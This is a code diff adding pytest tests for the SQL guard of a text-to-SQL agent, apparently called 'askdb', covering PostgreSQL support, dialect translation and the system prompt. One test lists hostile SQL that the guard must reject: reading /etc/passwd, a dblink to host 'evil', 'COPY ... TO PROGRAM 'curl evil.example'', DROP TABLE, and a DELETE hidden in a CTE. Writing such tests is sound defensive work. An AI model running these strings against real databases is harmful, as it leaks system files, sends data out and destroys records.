@@ -534,3 +534,70 @@ def test_grading_of_clarify_and_refusal_cases(con):
     case = {"history": [{"question": "Customers per segment?", "reply": {"semantic": {"metrics": ["customer_count"], "dimensions": ["segment"]}}}]}
     turns = case_history(case, con)
     assert len(turns) == 1 and turns[0].kind == "answered" and turns[0].total_rows == 3
+
+
+# --- PostgreSQL dialect: checks that need no server --------------------------------
+
+@pytest.mark.parametrize(
+    "sql",
+    [
+        "SELECT pg_read_file('/etc/passwd')",
+        "SELECT pg_sleep(100)",
+        "SELECT set_config('default_transaction_read_only', 'off', false)",
+        "SELECT current_setting('server_version')",
+        "SELECT lo_import('/etc/passwd')",
+        "SELECT * FROM dblink('host=evil', 'select 1') AS t(a int)",
+        "SELECT query_to_xml('select * from secrets', true, false, '')",
+        "SELECT * INTO copy_of_customers FROM customers",
+        "SELECT * FROM customers FOR UPDATE",
+        "SELECT * FROM pg_catalog.pg_user",
+        "SELECT * FROM pg_user",
+        "SELECT * FROM information_schema.tables",
+        "COPY customers TO PROGRAM 'curl evil.example'",
+        "DO $$ BEGIN DELETE FROM orders; END $$",
+        "WITH gone AS (DELETE FROM orders RETURNING *) SELECT * FROM gone",
+        "SELECT 1; DROP TABLE customers",
+        "SET default_transaction_read_only = off",
+    ],
+)
+def test_guard_rejects_postgres_escapes(sql):
+    with pytest.raises(UnsafeSQL):
+        check_sql(sql, TABLES, dialect="postgres")
+
+
+def test_guard_accepts_native_postgres_sql():
+    out = check_sql(
+        "SELECT EXTRACT(YEAR FROM order_date)::int AS yr, COUNT(*) FILTER (WHERE status = 'refunded') AS n "
+        "FROM orders GROUP BY 1",
+        TABLES,
+        dialect="postgres",
+    )
+    assert "EXTRACT(YEAR FROM order_date)" in out and out.rstrip().endswith("LIMIT 200")
+
+
+def test_governed_sql_is_translated_to_postgres():
+    request = {"metrics": ["revenue"], "dimensions": ["order_year", "order_quarter", "order_month"]}
+    native = check_sql(MODEL.compile(request), TABLES)
+    translated = check_sql(MODEL.compile(request), TABLES, dialect="postgres", read=MODEL.dialect)
+    assert "YEAR(orders.order_date)" in native
+    assert "EXTRACT(YEAR FROM orders.order_date)" in translated and "EXTRACT(QUARTER FROM" in translated
+    assert "YEAR(orders" not in translated.replace("EXTRACT(YEAR", "")
+
+
+def test_system_prompt_names_the_connected_dialect():
+    from askdb.agent import SQL_SYSTEM, system_prompt
+
+    assert system_prompt() == SQL_SYSTEM and "one DuckDB SELECT" in SQL_SYSTEM
+    assert "one PostgreSQL SELECT" in system_prompt("PostgreSQL") and "DuckDB" not in system_prompt("PostgreSQL")
+
+
+def test_open_database_never_falls_back_silently(monkeypatch):
+    from askdb.database import DuckDBDatabase, open_database
+
+    monkeypatch.delenv("DATABASE_URL", raising=False)
+    sample = open_database()
+    assert isinstance(sample, DuckDBDatabase) and sample.label == "DuckDB"
+    sample.close()
+    monkeypatch.setenv("DATABASE_URL", "host=localhost dbname=shop")
+    with pytest.raises(ValueError, match="postgresql://"):
+        open_database()
